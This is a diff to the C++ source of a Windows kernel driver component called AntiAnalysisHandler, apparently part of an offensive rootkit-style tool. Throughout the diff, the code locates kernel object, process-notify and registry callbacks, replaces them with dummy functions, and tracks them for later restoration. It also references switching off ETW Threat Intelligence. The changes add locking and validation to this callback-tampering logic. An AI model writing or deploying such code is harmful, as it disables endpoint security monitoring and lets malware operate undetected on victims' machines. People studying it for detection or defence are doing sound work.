@@ -1,9 +1,20 @@
 #include "pch.h"
 #include "AntiAnalysisHandler.h"
 
+/*
+* Description:
+* AntiAnalysisHandler initializes the callback lists and serializes callback changes.
+*
+* Parameters:
+* There are no parameters.
+*
+* Returns:
+* There is no return value.
+*/
 _IRQL_requires_max_(APC_LEVEL)
 AntiAnalysisHandler::AntiAnalysisHandler() {
 	prevEtwTiValue = 0;
+	callbackChangeLock.Init();
 
 	if (!InitializeList(&psRoutines))
 		ExRaiseStatus(STATUS_INSUFFICIENT_RESOURCES);
@@ -178,13 +189,14 @@ NTSTATUS AntiAnalysisHandler::EnableDisableEtwTI(_In_ bool enable) {
 * RestoreCallback restores a disabled callback to its registered list.
 *
 * Parameters:
-* @callback [_In_ IoctlKernelCallback&] -- Callback to remove.
+* @callback [_In_ IoctlKernelCallback&] -- Callback to restore.
 *
 * Returns:
 * @status   [NTSTATUS]					-- Whether successfuly restored or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS AntiAnalysisHandler::RestoreCallback(_In_ IoctlKernelCallback& callback) {
+	AutoLock changeLock(callbackChangeLock);
 	DisabledKernelCallback* callbackEntry = nullptr;
 
 	__try {
@@ -292,7 +304,16 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_Inout_ DisabledKernelCallback* ca
 */
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback) {
-	DisabledKernelCallback callbackEntry = { 0 };
+	if (!callback.CallbackAddress || callback.Type > CmRegistryType)
+		return STATUS_INVALID_PARAMETER;
+	AutoLock changeLock(callbackChangeLock);
+	if (FindCallback(callback))
+		return STATUS_OBJECT_NAME_COLLISION;
+	DisabledKernelCallback* callbackEntry = AllocateMemory<DisabledKernelCallback*>(sizeof(DisabledKernelCallback));
+	if (!callbackEntry)
+		return STATUS_INSUFFICIENT_RESOURCES;
+	callbackEntry->CallbackAddress = callback.CallbackAddress;
+	callbackEntry->Type = callback.Type;
 	NTSTATUS status = STATUS_NOT_FOUND;
 
 	if (callback.Type == ObProcessType || callback.Type == ObThreadType) {
@@ -323,9 +344,7 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 				}
 
 				if (operationAddress) {
-					callbackEntry.CallbackAddress = callback.CallbackAddress;
-					callbackEntry.CallbackEntry = reinterpret_cast<ULONG64>(currentObjectCallback->Entry);
-					callbackEntry.Type = callback.Type;
+					callbackEntry->CallbackEntry = reinterpret_cast<ULONG64>(currentObjectCallback->Entry);
 					status = STATUS_SUCCESS;
 					break;
 				}
@@ -357,20 +376,21 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 		}
 
 		status = ListAndReplacePsNotifyRoutines(&routines, replacerFunction, callback.CallbackAddress);
-		callbackEntry.CallbackAddress = callback.CallbackAddress;
-		callbackEntry.Type = callback.Type;
 	}
 	else if (callback.Type == CmRegistryType) {
 		IoctlCallbackList<CmCallback> callbacks{};
 		ULONG64 replacerFunction = reinterpret_cast<ULONG64>(RegistryCallbackDummyFunction);
 
 		status = ListAndReplaceRegistryCallbacks(nullptr, replacerFunction, callback.CallbackAddress);
-		callbackEntry.CallbackAddress = callback.CallbackAddress;
-		callbackEntry.Type = callback.Type;
 	}
 
-	if (NT_SUCCESS(status))
-		status = AddCallback(callbackEntry) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+	if (NT_SUCCESS(status)) {
+		CallbackList* list = (callback.Type == ObProcessType || callback.Type == ObThreadType) ? &obCallbacks :
+			callback.Type == CmRegistryType ? &cmCallbacks : &psRoutines;
+		AddEntry<CallbackList, DisabledKernelCallback>(list, callbackEntry);
+	}
+	else
+		FreeVirtualMemory(callbackEntry);
 	return status;
 }
 
@@ -526,6 +546,7 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 		}
 	}
 	currentCallback = reinterpret_cast<PCM_CALLBACK>(cmCallbacks.sigCallbackList);
+	bool replaced = false;
 
 	do {
 		if (currentCallback->Function == 0) {
@@ -533,8 +554,9 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 			continue;
 		}
 
-		if (replacedFunction == currentCallback->Function) {
+		if (replacedFunction && replacedFunction == currentCallback->Function) {
 			currentCallback->Function = replacerFunction;
+			replaced = true;
 			break;
 		}
 
@@ -568,7 +590,7 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 	} while (static_cast<PVOID>(currentCallback) != cmCallbacks.sigCallbackList);
 
 	ExReleasePushLockExclusiveEx(&cmCallbacks.sigCallbackListLock, 0);
-	return status;
+	return replacedFunction && !replaced ? STATUS_NOT_FOUND : status;
 }
 
 /*
@@ -940,52 +962,6 @@ char* AntiAnalysisHandler::MatchCallback(_In_ PVOID callack) {
 		ExRaiseStatus(status);
 	}
 	return driverName;
-}
-
-/*
-* Description:
-* AddCallback is responsible for adding a disabled callback to the list of disabled callbacks.
-*
-* Parameters:
-* @Callback	  [_In_ DisabledKernelCallback&] -- Callback to add.
-*
-* Returns:
-* @bool										 -- True if succeeded else false.
-*/
-_IRQL_requires_max_(APC_LEVEL)
-bool AntiAnalysisHandler::AddCallback(_In_ DisabledKernelCallback& callback) {
-	if (callback.CallbackAddress == 0 || callback.Type > CmRegistryType)
-		return false;
-	DisabledKernelCallback* entry = FindCallback(callback);
-
-	if (entry)
-		return false;
-
-	entry = AllocateMemory<DisabledKernelCallback*>(sizeof(DisabledKernelCallback));
-
-	if (!entry)
-		return false;
-	entry->CallbackAddress = callback.CallbackAddress;
-	entry->CallbackEntry = callback.CallbackEntry;
-	entry->Type = callback.Type;
-
-	switch (entry->Type) {
-	case ObProcessType:
-	case ObThreadType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&obCallbacks, entry);
-		break;
-	case PsCreateProcessType:
-	case PsCreateProcessTypeEx:
-	case PsCreateThreadType:
-	case PsCreateThreadTypeNonSystemThread:
-	case PsImageLoadType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&psRoutines, entry);
-		break;
-	case CmRegistryType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&cmCallbacks, entry);
-		break;
-	}
-	return true;
 }
 
 /*
